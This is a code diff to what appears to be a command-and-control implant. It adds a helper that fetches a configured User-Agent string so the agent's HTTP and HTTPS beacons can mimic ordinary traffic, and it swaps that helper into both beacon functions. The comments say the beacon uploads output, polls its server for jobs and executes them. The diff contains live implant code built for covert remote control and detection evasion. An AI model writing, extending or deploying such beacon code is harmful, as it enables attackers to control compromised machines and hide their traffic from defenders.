@@ -314,6 +314,16 @@ def _cycle_tcp(tc_h, tc_p):
 lr_i = 0          # legacy cross-function loop counter (explicit top-level global)
 
 
+def _agent_ua():
+    # Beacon mimicry: the UA configured in C2/UA (stamped by ua_probe.cube).
+    # config.get() RAISES on a missing key -> always guard with config.has.
+    if config.has("C2", "UA"):
+        ua_v = config.get("C2", "UA")
+        if istype(ua_v, 3):
+            return ua_v
+    return ""
+
+
 def _beacon_http(bb_h, bb_p):
     # One HTTP beacon: upload pending output (one POST /beacon), poll for
     # jobs, execute them, buffer their output for the next beacon.
@@ -328,7 +338,7 @@ def _beacon_http(bb_h, bb_p):
     # Beacon mimicry: a UA configured in C2/UA (e.g. by ua_probe.cube)
     # rides with every beacon; absent key -> no User-Agent header, the
     # historical behavior.
-    bb_ua = config.get("C2", "UA")
+    bb_ua = _agent_ua()
     if bb_ua != "":
         bb_req = bb_req + "User-Agent: " + bb_ua + "\r\n"
     bb_req = bb_req + "Content-Length: " + str(len(bb_body)) + "\r\n"
@@ -614,7 +624,7 @@ def _beacon_https(bs_h, bs_p):
 
     bs_url = "https://" + bs_h + ":" + bs_p + "/beacon"
     bs_hdrs = "Content-Type: text/plain\n"
-    bs_ua = config.get("C2", "UA")
+    bs_ua = _agent_ua()
     if bs_ua != "":
         bs_hdrs = bs_hdrs + "User-Agent: " + bs_ua + "\n"
     bs_resp = http.request_body("POST", bs_url, bs_body, bs_hdrs)
